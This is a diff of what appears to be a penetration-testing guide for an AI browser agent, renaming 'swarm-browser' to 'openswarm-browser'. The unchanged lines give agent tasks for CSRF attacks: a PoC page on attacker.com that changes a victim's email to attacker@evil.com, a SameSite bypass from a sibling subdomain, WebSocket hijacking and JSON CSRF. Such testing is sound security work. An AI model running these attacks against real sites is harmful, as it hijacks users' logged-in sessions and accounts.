@@ -103,7 +103,7 @@ fetch('/api/heartbeat', {method: 'POST', body: JSON.stringify(data)})
 
     ```bash
     # Basic CSRF validation — confirm cookies sent cross-origin
-    swarm-browser \
+    openswarm-browser \
       "Task: Host a CSRF PoC HTML page at https://attacker.com/poc.html that auto-submits \
        a form to https://target.com/email/change with new email=attacker@evil.com. \
        Open the PoC page in a browser that is already logged into target.com. \
@@ -111,21 +111,21 @@ fetch('/api/heartbeat', {method: 'POST', body: JSON.stringify(data)})
        (2) the status code of the request, (3) whether the email actually changed."
 
     # SameSite bypass verification — sibling subdomain
-    swarm-browser \
+    openswarm-browser \
       "Task: Open https://evil.target.com (a sibling subdomain of https://app.target.com). \
        From https://evil.target.com, send a POST request to https://app.target.com/settings/email \
        with a form. Check if the victim's cookies for app.target.com are sent with this \
        cross-subdomain request (SameSite=Lax should block this). Report what cookies were sent."
 
     # WebSocket CSRF (CSWSH) validation
-    swarm-browser \
+    openswarm-browser \
       "Task: Open https://attacker.com/ws-poc.html that creates a WebSocket connection to \
        wss://target.com/hubs/sensitive. Check if the browser sends session cookies with \
        the WebSocket handshake. Report whether the WebSocket connection succeeds and what \
        actions can be performed through it."
 
     # JSON CSRF via text/plain enctype
-    swarm-browser \
+    openswarm-browser \
       "Task: Open a CSRF PoC page that uses enctype='text/plain' to send JSON-like body. \
        Target endpoint: https://target.com/api/data. Check if the cross-origin request \
        succeeds without a preflight OPTIONS request (Content-Type: text/plain is simple). \
